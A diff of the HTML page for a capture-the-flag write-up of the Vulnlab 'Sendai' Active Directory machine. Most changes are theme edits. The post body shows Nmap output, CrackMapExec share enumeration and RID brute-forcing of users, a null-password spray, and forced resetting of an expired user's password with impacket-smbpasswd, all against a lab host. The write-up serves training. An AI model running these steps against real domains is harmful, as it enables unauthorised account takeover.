@@ -1,12 +1,12 @@
 <!DOCTYPE html>
-<html lang="en" data-appearance="auto" data-view="list">
+<html lang="en" data-appearance="auto">
 
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
   <title>Sendai - Vulnlab · serioton</title>
   <meta name="color-scheme" content="light dark">
-  <meta name="theme-color" content="#f4f6fa">
+  <meta name="theme-color" content="#fafafa">
   <link rel="canonical" href="https://seriotonctf.github.io/Sendai-Vulnlab/">
   <meta name="google-site-verification" content="LRXlb96eJZdorgjhDUO6FwmpjXL9noPqs730qA_anbg">
   
@@ -40,27 +40,22 @@
     (function () {
       var d = document.documentElement, s = null;
       d.classList.add('js');
-      try { s = localStorage.getItem('morpho-appearance'); } catch (e) {}
+      try { s = localStorage.getItem('sumi-appearance') || localStorage.getItem('morpho-appearance'); } catch (e) {}
       var a = s || d.getAttribute('data-appearance');
       var dark = a === 'dark' || (a === 'auto' && matchMedia('(prefers-color-scheme: dark)').matches);
-      var v = null;
-      
       d.setAttribute('data-appearance', a);
       d.setAttribute('data-theme', dark ? 'dark' : 'light');
-      if (dark) document.querySelector('meta[name="theme-color"]').content = '#0a0e18';
-      
+      if (dark) document.querySelector('meta[name="theme-color"]').content = '#151617';
     })();
   </script>
-  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/bricolage-grotesque-latin.woff2">
   <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/ibm-plex-sans-latin.woff2">
+  <link rel="preload" as="font" type="font/woff2" crossorigin href="/fonts/jetbrains-mono-latin.woff2">
   
-<link rel="stylesheet" href="/css/morpho.css">
+<link rel="stylesheet" href="/css/sumi.css">
 
   <style>
-    :root { --accent: #2547d0; }
-    [data-theme="dark"] { --accent: #7d95ff; }
     
-    :root { --font-prose: "IBM Plex Sans", ui-sans-serif, system-ui, -apple-system, "Segoe UI", sans-serif; }
+    
     @view-transition { navigation: auto; }
   </style>
   <link rel="apple-touch-icon" href="/img/cat-icon-touch.png">
@@ -69,45 +64,25 @@
 
 
 
+  <script type="speculationrules">{"prefetch":[{"where":{"and":[{"href_matches":"/*"},{"not":{"href_matches":"/*.*"}}]},"eagerness":"moderate"}]}</script>
 <meta name="generator" content="Hexo 6.3.0"><script defer src="https://cloud.umami.is/script.js" data-website-id="d3055fdb-ca5d-4cda-9e97-594c34c16316" data-domains="seriotonctf.github.io"></script></head>
 
-<body class="is-post body-plex">
+<body class="is-post">
   <a class="skip-link" href="#main">Skip to content</a>
   <header class="site-header" data-header>
-  <div class="header-inner">
+  <div class="wrap header-inner">
     <a class="brand" href="/" aria-label="serioton">
       
-<svg class="wing-mark" viewBox="0 0 32 32" width="28" height="28" aria-hidden="true">
-  <defs>
-    <linearGradient id="wing-sheen-h" x1="0" y1="0" x2="1" y2="1">
-      <stop offset="0" stop-color="var(--sheen-a)"/>
-      <stop offset=".55" stop-color="var(--sheen-b)"/>
-      <stop offset="1" stop-color="var(--sheen-c)"/>
-    </linearGradient>
-  </defs>
-  <g fill="url(#wing-sheen-h)">
-    <path d="M15.2 14.6C12.4 6.8 6.4 2.9 3.4 4.6 0.6 6.2 2.2 12.6 8.6 14.9c2.1.8 4.3 1 6.6.9z"/>
-    <path d="M16.8 14.6c2.8-7.8 8.8-11.7 11.8-10 2.8 1.6 1.2 8-5.2 10.3-2.1.8-4.3 1-6.6.9z"/>
-    <path d="M15.2 17.2c-4.6-.4-8.6 1.2-9.6 4.4-.9 3 1.4 5.6 4.3 4.6 2.8-1 4.6-4.6 5.3-9z"/>
-    <path d="M16.8 17.2c4.6-.4 8.6 1.2 9.6 4.4.9 3-1.4 5.6-4.3 4.6-2.8-1-4.6-4.6-5.3-9z"/>
-  </g>
-  <rect x="15.35" y="10.5" width="1.3" height="15" rx=".65" fill="var(--ink)"/>
-</svg>
-
       <span class="brand-name">serioton</span>
     </a>
     <nav class="site-nav" aria-label="Primary" data-nav>
       <ul>
         
-          <li><a href="/">Home</a></li>
+          <li><a href="/">Posts</a></li>
         
           <li><a href="/categories/cheatsheet/">Cheatsheets</a></li>
         
-          <li><a href="/archives/">Archives</a></li>
-        
           <li><a href="/tags/">Tags</a></li>
-        
-          <li><a href="/categories/">Categories</a></li>
         
           <li><a href="/about/">About</a></li>
         
@@ -115,10 +90,8 @@
     </nav>
     <div class="header-actions">
       
-      <button class="search-trigger" type="button" data-search-open>
+      <button class="icon-btn" type="button" data-search-open aria-keyshortcuts="/" aria-label="Search" title="Search ( / )">
         <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m21 21-4.34-4.34" /><circle cx="11" cy="11" r="8" /></svg>
-        <span class="search-trigger-label">Search</span>
-        <kbd class="search-trigger-kbd" data-mod-key aria-hidden="true">Ctrl K</kbd>
       </button>
       
       <button class="icon-btn appearance-btn" type="button" data-appearance-toggle
@@ -133,225 +106,370 @@
       </button>
     </div>
   </div>
-  <div class="read-progress" data-progress aria-hidden="true"></div>
 </header>
 
   <main id="main" class="main" tabindex="-1">
     
-    
-<article class="post" style="--h: 227">
+<article class="wrap post has-toc">
   <header class="post-head">
-    <div class="post-wash" aria-hidden="true"></div>
-    <div class="wrap post-head-inner">
-      
-        <nav class="crumbs" aria-label="Category">
-          <a style="--cat-l:#2f5bd3;--cat-d:#8aa8ff" href="/categories/writeups/">writeups</a>
-        </nav>
-      
-      <h1 class="post-title">Sendai - Vulnlab</h1>
-      
-      
+    <h1>Sendai - Vulnlab</h1>
+    
 <ul class="post-meta">
+  <li><a href="/categories/writeups/">Writeups</a></li>
   <li><time datetime="2024-03-17T17:13:40.000Z">Mar 17, 2024</time></li>
-  <li class="meta-updated">Updated <time datetime="2026-05-24T17:17:00.000Z">May 24, 2026</time></li>
+  <li>Updated <time datetime="2026-05-24T17:17:00.000Z">May 24, 2026</time></li>
   <li>3 min read</li>
-  <li class="meta-words">653 words</li>
 </ul>
 
-      
-    </div>
+    
+    
   </header>
 
-  <div class="wrap post-grid">
-    <div class="post-main">
-      <div class="prose" data-prose
-           data-copy="Copy" data-copied="Copied"
-           data-expand="Show all {n} lines" data-collapse="Collapse"
-           data-fold="30"
-           data-code-copy="1"
-           data-lightbox="1">
-        <p>Sendai is a medium Active Directory machine from Vulnlab, created by xct. This box is a retiring hiring challenge offering multiple paths for exploitation. The path I’ve taken involves resetting a user password with <code>STATUS_PASSWORD_MUST_CHANGE</code> status, abusing GenericALL permissions, and reading the gMSA password. For privilege escalation, we exploit both ESC4 and ESC1.</p>
-<h2 id="NMAP"><a href="#NMAP" class="headerlink" title="NMAP"></a>NMAP</h2><figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">PORT     STATE SERVICE</span><br><span class="line">53/tcp   open  domain</span><br><span class="line">80/tcp   open  http</span><br><span class="line">88/tcp   open  kerberos-sec</span><br><span class="line">135/tcp  open  msrpc</span><br><span class="line">139/tcp  open  netbios-ssn</span><br><span class="line">389/tcp  open  ldap</span><br><span class="line">443/tcp  open  https</span><br><span class="line">445/tcp  open  microsoft-ds</span><br><span class="line">464/tcp  open  kpasswd5</span><br><span class="line">593/tcp  open  http-rpc-epmap</span><br><span class="line">636/tcp  open  ldapssl</span><br><span class="line">3268/tcp open  globalcatLDAP</span><br><span class="line">3269/tcp open  globalcatLDAPssl</span><br><span class="line">3389/tcp open  ms-wbt-server</span><br></pre></td></tr></table></div></figure>
+  <div class="post-main">
+    <div class="prose" data-prose
+         data-copied="Copied" data-collapse="Collapse"
+         data-lightbox="1">
+      <p>Sendai is a medium Active Directory machine from Vulnlab, created by xct. This box is a retiring hiring challenge offering multiple paths for exploitation. The path I’ve taken involves resetting a user password with <code>STATUS_PASSWORD_MUST_CHANGE</code> status, abusing GenericALL permissions, and reading the gMSA password. For privilege escalation, we exploit both ESC4 and ESC1.</p>
+<h2 id="NMAP"><a href="#NMAP" class="headerlink" title="NMAP"></a>NMAP</h2><figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>PORT     STATE SERVICE
+53/tcp   open  domain
+80/tcp   open  http
+88/tcp   open  kerberos-sec
+135/tcp  open  msrpc
+139/tcp  open  netbios-ssn
+389/tcp  open  ldap
+443/tcp  open  https
+445/tcp  open  microsoft-ds
+464/tcp  open  kpasswd5
+593/tcp  open  http-rpc-epmap
+636/tcp  open  ldapssl
+3268/tcp open  globalcatLDAP
+3269/tcp open  globalcatLDAPssl
+3389/tcp open  ms-wbt-server</pre></div></figure>
 <p>From the Nmap scan, we can see that we are dealing with a Domain Controller, as indicated by the presence of DNS, Kerberos and LDAP.</p>
 <h2 id="SMB"><a href="#SMB" class="headerlink" title="SMB"></a>SMB</h2><p>Let’s start by enumerating SMB using CrackMapExec</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme smb 10.10.79.192 -u &#x27;meow&#x27; -p &#x27;&#x27; --users --shares</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [+] sendai.vl\meow:</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [*] Enumerated shares</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               Share           Permissions     Remark</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               -----           -----------     ------</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               ADMIN$                          Remote Admin</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               C$                              Default share</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               config</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               IPC$            READ            Remote IPC</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               NETLOGON                        Logon server share</span><br><span class="line is-out">SMB         10.10.79.192   445    DC                        READ            company share</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               SYSVOL                          Logon server share</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               Users           READ</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [*] Trying to dump local users with SAMRPC protocol</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cme smb 10.10.79.192 -u &#x27;meow&#x27; -p &#x27;&#x27; --users --shares</span>
+SMB         10.10.79.192   445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)
+SMB         10.10.79.192   445    DC               [+] sendai.vl\meow:
+SMB         10.10.79.192   445    DC               [*] Enumerated shares
+SMB         10.10.79.192   445    DC               Share           Permissions     Remark
+SMB         10.10.79.192   445    DC               -----           -----------     ------
+SMB         10.10.79.192   445    DC               ADMIN$                          Remote Admin
+SMB         10.10.79.192   445    DC               C$                              Default share
+SMB         10.10.79.192   445    DC               config
+SMB         10.10.79.192   445    DC               IPC$            READ            Remote IPC
+SMB         10.10.79.192   445    DC               NETLOGON                        Logon server share
+SMB         10.10.79.192   445    DC                        READ            company share
+SMB         10.10.79.192   445    DC               SYSVOL                          Logon server share
+SMB         10.10.79.192   445    DC               Users           READ
+SMB         10.10.79.192   445    DC               [*] Trying to dump local users with SAMRPC protocol</pre></div></figure>
 <p>As shown, we can list shares with any user we enter and a null password. Let’s try to get a list of usernames using the <code class="nb">--rid-brute</code> flag</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme smb 10.10.79.192 -u &#x27;meow&#x27; -p &#x27;&#x27; --rid-brute</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [+] sendai.vl\meow:</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               498: SENDAI\Enterprise Read-only Domain Controllers (SidTypeGroup)</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               500: SENDAI\Administrator (SidTypeUser)</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               501: SENDAI\Guest (SidTypeUser)</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               502: SENDAI\krbtgt (SidTypeUser)</span><br><span class="line is-out">[SNIP]</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               1107: SENDAI\staff (SidTypeGroup)</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               1108: SENDAI\Dorothy.Jones (SidTypeUser)</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               1109: SENDAI\Kerry.Robinson (SidTypeUser)</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               1110: SENDAI\Naomi.Gardner (SidTypeUser)</span><br><span class="line is-out">[SNIP]</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cme smb 10.10.79.192 -u &#x27;meow&#x27; -p &#x27;&#x27; --rid-brute</span>
+SMB         10.10.79.192   445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)
+SMB         10.10.79.192   445    DC               [+] sendai.vl\meow:
+SMB         10.10.79.192   445    DC               498: SENDAI\Enterprise Read-only Domain Controllers (SidTypeGroup)
+SMB         10.10.79.192   445    DC               500: SENDAI\Administrator (SidTypeUser)
+SMB         10.10.79.192   445    DC               501: SENDAI\Guest (SidTypeUser)
+SMB         10.10.79.192   445    DC               502: SENDAI\krbtgt (SidTypeUser)
+[SNIP]
+SMB         10.10.79.192   445    DC               1107: SENDAI\staff (SidTypeGroup)
+SMB         10.10.79.192   445    DC               1108: SENDAI\Dorothy.Jones (SidTypeUser)
+SMB         10.10.79.192   445    DC               1109: SENDAI\Kerry.Robinson (SidTypeUser)
+SMB         10.10.79.192   445    DC               1110: SENDAI\Naomi.Gardner (SidTypeUser)
+[SNIP]</pre></div></figure>
 <p>That worked, and we successfully got a list of all the users in the domain. Let’s get just the users and put them in a new file</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cat all.txt | cut -d &#x27;\&#x27; -f2 | awk &#x27;&#123;print $1&#125;&#x27; | tee users.txt</span><br><span class="line is-out">Administrator</span><br><span class="line is-out">sqlsvc</span><br><span class="line is-out">websvc</span><br><span class="line is-out">staff</span><br><span class="line is-out">Dorothy.Jones</span><br><span class="line is-out">Kerry.Robinson</span><br><span class="line is-out">Naomi.Gardner</span><br><span class="line is-out">Anthony.Smith</span><br><span class="line is-out">Susan.Harper</span><br><span class="line is-out">Stephen.Simpson</span><br><span class="line is-out">Marie.Gallagher</span><br><span class="line is-out">Kathleen.Kelly</span><br><span class="line is-out">Norman.Baxter</span><br><span class="line is-out">Jason.Brady</span><br><span class="line is-out">Elliot.Yates</span><br><span class="line is-out">[SNIP]</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cat all.txt | cut -d &#x27;\&#x27; -f2 | awk &#x27;&#123;print $1&#125;&#x27; | tee users.txt</span>
+Administrator
+sqlsvc
+websvc
+staff
+Dorothy.Jones
+Kerry.Robinson
+Naomi.Gardner
+Anthony.Smith
+Susan.Harper
+Stephen.Simpson
+Marie.Gallagher
+Kathleen.Kelly
+Norman.Baxter
+Jason.Brady
+Elliot.Yates
+[SNIP]</pre></div></figure>
 <p>We can attempt to spray a null password with this list of usernames</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme smb sendai.vl -u users.txt -p &#x27;&#x27; --continue-on-success</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)</span><br><span class="line is-out">...</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [+] sendai.vl\staff:</span><br><span class="line is-out">...</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [-] sendai.vl\Elliot.Yates: STATUS_PASSWORD_MUST_CHANGE</span><br><span class="line is-out">...</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [-] sendai.vl\Thomas.Powell: STATUS_PASSWORD_MUST_CHANGE</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [+] sendai.vl\ca-operators:</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [+] sendai.vl\admsvc:</span><br><span class="line is-out">...</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [+] sendai.vl\support:</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cme smb sendai.vl -u users.txt -p &#x27;&#x27; --continue-on-success</span>
+SMB         10.10.79.192   445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)
+...
+SMB         10.10.79.192   445    DC               [+] sendai.vl\staff:
+...
+SMB         10.10.79.192   445    DC               [-] sendai.vl\Elliot.Yates: STATUS_PASSWORD_MUST_CHANGE
+...
+SMB         10.10.79.192   445    DC               [-] sendai.vl\Thomas.Powell: STATUS_PASSWORD_MUST_CHANGE
+SMB         10.10.79.192   445    DC               [+] sendai.vl\ca-operators:
+SMB         10.10.79.192   445    DC               [+] sendai.vl\admsvc:
+...
+SMB         10.10.79.192   445    DC               [+] sendai.vl\support:</pre></div></figure>
 <h2 id="Password-Change"><a href="#Password-Change" class="headerlink" title="Password Change"></a>Password Change</h2><p>We notice something interesting, the users Elliot and Thomas both have <code>STATUS_PASSWORD_MUST_CHANGE</code>. A quick google search led us to this post here that explains how to reset the password <a target="_blank" rel="noopener" href="https://www.n00py.io/2021/09/resetting-expired-passwords-remotely/">Resetting an Expired Password Remotely</a>. I also found this writeup very helpful <a target="_blank" rel="noopener" href="https://snovvcrash.rocks/2020/10/31/pretending-to-be-smbpasswd-with-impacket.html">Pretending to Be smbpasswd with impacket</a> because we can just use <code class="nb">impacket-smbpasswd</code> and set the new password. For this, we can use the following command:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>impacket-smbpasswd -newpass Passw0rd@ &#x27;Elliot.Yates&#x27;:@10.10.79.192</span><br><span class="line is-out">Impacket v0.12.0.dev1+20231114.165227.4b56c18a - Copyright 2023 Fortra</span><br><span class="line is-out"></span><br><span class="line is-out">===============================================================================</span><br><span class="line is-out">  Warning: This functionality will be deprecated in the next Impacket version</span><br><span class="line is-out">===============================================================================</span><br><span class="line is-out"></span><br><span class="line is-out">Current SMB password:</span><br><span class="line is-out">[!] Password is expired, trying to bind with a null session.</span><br><span class="line is-out">[*] Password was changed successfully.</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>impacket-smbpasswd -newpass Passw0rd@ &#x27;Elliot.Yates&#x27;:@10.10.79.192</span>
+Impacket v0.12.0.dev1+20231114.165227.4b56c18a - Copyright 2023 Fortra
+
+===============================================================================
+  Warning: This functionality will be deprecated in the next Impacket version
+===============================================================================
+
+Current SMB password:
+[!] Password is expired, trying to bind with a null session.
+[*] Password was changed successfully.</pre></div></figure>
 <p>Here, I set the password <code class="nb">Passw0rd@</code> for the user <code class="nb">Elliot.Yates</code>. If it asks for the current SMB password we can just press enter for a blank password. Now that we successfully reset Elliot’s password, we can enumerate further</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme smb sendai.vl -u Elliot.Yates -p &#x27;Passw0rd@&#x27; --shares</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [+] sendai.vl\Elliot.Yates:Passw0rd@</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               [*] Enumerated shares</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               Share           Permissions     Remark</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               -----           -----------     ------</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               ADMIN$                          Remote Admin</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               C$                              Default share</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               config          READ,WRITE</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               IPC$            READ            Remote IPC</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               NETLOGON        READ            Logon server share</span><br><span class="line is-out">SMB         10.10.79.192   445    DC                        READ,WRITE      company share</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               SYSVOL          READ            Logon server share</span><br><span class="line is-out">SMB         10.10.79.192   445    DC               Users           READ</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>cme smb sendai.vl -u Elliot.Yates -p &#x27;Passw0rd@&#x27; --shares</span>
+SMB         10.10.79.192   445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)
+SMB         10.10.79.192   445    DC               [+] sendai.vl\Elliot.Yates:Passw0rd@
+SMB         10.10.79.192   445    DC               [*] Enumerated shares
+SMB         10.10.79.192   445    DC               Share           Permissions     Remark
+SMB         10.10.79.192   445    DC               -----           -----------     ------
+SMB         10.10.79.192   445    DC               ADMIN$                          Remote Admin
+SMB         10.10.79.192   445    DC               C$                              Default share
+SMB         10.10.79.192   445    DC               config          READ,WRITE
+SMB         10.10.79.192   445    DC               IPC$            READ            Remote IPC
+SMB         10.10.79.192   445    DC               NETLOGON        READ            Logon server share
+SMB         10.10.79.192   445    DC                        READ,WRITE      company share
+SMB         10.10.79.192   445    DC               SYSVOL          READ            Logon server share
+SMB         10.10.79.192   445    DC               Users           READ</pre></div></figure>
 <p>Elliot has read and write access to the <code class="nb">config</code> share, let’s use <code class="nb">smbclient</code> to connect and explore it</p>
